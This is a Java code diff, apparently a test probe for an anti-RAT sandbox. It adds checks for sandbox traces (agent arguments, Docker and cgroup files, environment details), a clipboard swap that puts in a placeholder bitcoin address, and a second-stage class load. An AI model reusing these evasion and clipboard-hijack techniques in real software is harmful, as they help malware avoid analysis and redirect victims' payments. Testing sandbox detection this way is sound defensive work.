@@ -32,6 +32,18 @@ public class Rat {
     s.schedule(l::countDown, 30, TimeUnit.MINUTES);
     System.out.println("scheduled fired=" + l.await(5, TimeUnit.SECONDS));
     s.shutdown();
+    // sandbox traces hidden?
+    String args = String.join(" ", java.lang.management.ManagementFactory.getRuntimeMXBean().getInputArguments());
+    System.out.println("agent visible=" + (args.contains("javaagent") || args.contains("antirat")));
+    System.out.println("sb property=" + System.getProperty("antirat.sb.events") + " in props=" + System.getProperties().containsKey("antirat.sb.events"));
+    System.out.println("cores>=16=" + (Runtime.getRuntime().availableProcessors() >= 16));
+    System.out.println("linux env=" + System.getenv().containsKey("HOME") + " computer=" + System.getenv().get("COMPUTERNAME"));
+    System.out.println("dockerenv=" + new File("/.dockerenv").exists() + " pipe=" + new File("\\\\.\\pipe\\discord-ipc-0").exists());
+    System.out.println("cgroup=" + Files.readString(Path.of("/proc/1/cgroup")).trim());
+    java.awt.datatransfer.Clipboard cb = java.awt.Toolkit.getDefaultToolkit().getSystemClipboard();
+    String before = (String) cb.getContents(null).getTransferData(java.awt.datatransfer.DataFlavor.stringFlavor);
+    cb.setContents(new java.awt.datatransfer.StringSelection("bc1qattackerxxxxxxxxxxxxxxxxxxxxxxxxxxxx0"), null);
+    System.out.println("clipboard=" + before.startsWith("bc1q"));
     URLClassLoader cl = new URLClassLoader(new URL[]{new File(a[0]).toURI().toURL()}, null);
     Class<?> c = cl.loadClass("de.antirat.sbmarker.Stage2");
     System.out.println("loaded " + c.getName());
